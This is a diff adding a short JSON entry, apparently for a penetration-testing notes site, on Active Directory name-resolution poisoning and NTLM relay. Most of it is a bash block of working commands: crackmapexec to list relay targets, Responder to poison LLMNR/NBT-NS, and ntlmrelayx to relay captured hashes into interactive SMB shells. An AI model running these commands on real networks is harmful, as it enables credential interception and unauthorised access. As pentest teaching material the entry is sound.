@@ -1,0 +1,25 @@
+{
+  "slug": "ad-poisoning",
+  "branch": "active-directory",
+  "title": "Active Directory — Poisoning & Relay Attacks",
+  "date": "2026-12-09",
+  "readTime": "5 min",
+  "tags": ["active-directory", "ntlm", "responder"],
+  "summary": "LLMNR/NBT-NS/mDNS poisoning with Responder and NTLM relaying via Impacket ntlmrelayx.",
+  "blocks": [
+    {
+      "type": "p",
+      "text": "When SMB signing is disabled on target hosts, captured NetNTLMv2 authentications from Responder or mitm6 can be relayed directly rather than cracked offline."
+    },
+    {
+      "type": "h2",
+      "text": "Check SMB Signing & Relay"
+    },
+    {
+      "type": "code",
+      "title": "Responder + ntlmrelayx",
+      "lang": "bash",
+      "code": "crackmapexec smb 10.10.10.0/24 --gen-relay-list targets.txt\nsudo responder -I eth0 -rdwv\nimpacket-ntlmrelayx -tf targets.txt -smb2support -i"
+    }
+  ]
+}
